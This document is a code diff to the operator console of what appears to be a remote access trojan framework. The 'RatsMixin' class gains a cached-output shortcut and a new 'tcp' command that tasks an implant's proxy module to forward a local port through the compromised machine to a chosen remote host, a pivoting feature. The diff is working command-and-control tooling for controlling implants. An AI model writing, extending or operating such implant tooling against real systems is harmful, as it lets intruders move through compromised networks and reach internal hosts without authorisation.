@@ -584,6 +584,22 @@ class RatsMixin:
             if not self._need_rat(): return
             rat_id = self.active_rat
 
+        # Fast path: no args, active rat — show from TaskMonitor cache if warm,
+        # avoiding a round-trip for the common "just got a popup, type output" case.
+        if not show_all and not rat_ref:
+            monitor = getattr(self, '_task_monitor', None)
+            if monitor is not None:
+                rec = monitor.last_output(rat_id)
+                if rec:
+                    prompt_str = self._output_prompt(rat_id)
+                    self._print_task({
+                        "display":      rec.get("display"),
+                        "output":       rec.get("output", ""),
+                        "scheduled_at": rec.get("completed_at"),
+                        "completed_at": rec.get("completed_at", 0),
+                    }, prompt_str)
+                    return
+
         s, url = self._session()
         if not s: return
 
@@ -1308,5 +1324,67 @@ class RatsMixin:
             info("Usage:  socks5 start [port]  |  socks5 stop  |  socks5 status")
 
     def complete_socks5(self, text, line, begidx, endidx):
+        subs = ['start', 'stop', 'status']
+        return [s for s in subs if s.startswith(text)]
+
+    # ── TCP port-forward proxy ────────────────────────────────────────────────
+
+    def do_tcp(self, arg):
+        """tcp start <lport> <rhost> <rport> | stop | status  —  TCP port-forward through implant (ssh -L style)"""
+        parts = arg.split()
+        sub = parts[0] if parts else 'help'
+
+        if sub == 'start':
+            if not self._need_rat(): return
+            if len(parts) < 4:
+                err("Usage: tcp start <lport> <rhost> <rport>")
+                return
+            lport, rhost, rport = parts[1], parts[2], parts[3]
+            s, url = self._session()
+            if not s: return
+            module_id = self._find_module_by_type(s, url, "tcp_proxy")
+            if not module_id:
+                err("tcp_proxy module not loaded — run 'reload' or restart the server")
+                return
+            task_id, _ = self._dispatch_task(
+                s, url, module_id,
+                {"lport": lport, "rhost": rhost, "rport": rport},
+                wait=False)
+            if task_id is None: return
+            self._tcp_task_id = task_id
+            ok(f"TCP forward starting  127.0.0.1:{lport} → {rhost}:{rport}")
+            info(f"Task: {task_id}")
+            warn("Implant is single-threaded — stop proxy before issuing other commands")
+
+        elif sub == 'stop':
+            task_id = getattr(self, '_tcp_task_id', None)
+            if not task_id:
+                err("No active TCP forward tracked in this session")
+                return
+            s, url = self._session()
+            if not s: return
+            resp = s.post(f"{url}/api/tasks/{task_id}/stop")
+            if resp.ok:
+                msg = resp.text.strip()
+                if msg == 'cancelled':
+                    ok("TCP forward cancelled (implant hadn't picked it up yet)")
+                else:
+                    ok("TCP forward stopped")
+                self._tcp_task_id = None
+            else:
+                warn(f"Stop returned {resp.status_code}: {resp.text}")
+                info("The implant may not have picked up the task yet — try again in a few seconds")
+
+        elif sub == 'status':
+            task_id = getattr(self, '_tcp_task_id', None)
+            if task_id:
+                ok(f"TCP forward active  (task: {task_id})")
+            else:
+                info("No active TCP forward in this session")
+
+        else:
+            info("Usage:  tcp start <lport> <rhost> <rport>  |  tcp stop  |  tcp status")
+
+    def complete_tcp(self, text, line, begidx, endidx):
         subs = ['start', 'stop', 'status']
         return [s for s in subs if s.startswith(text)]
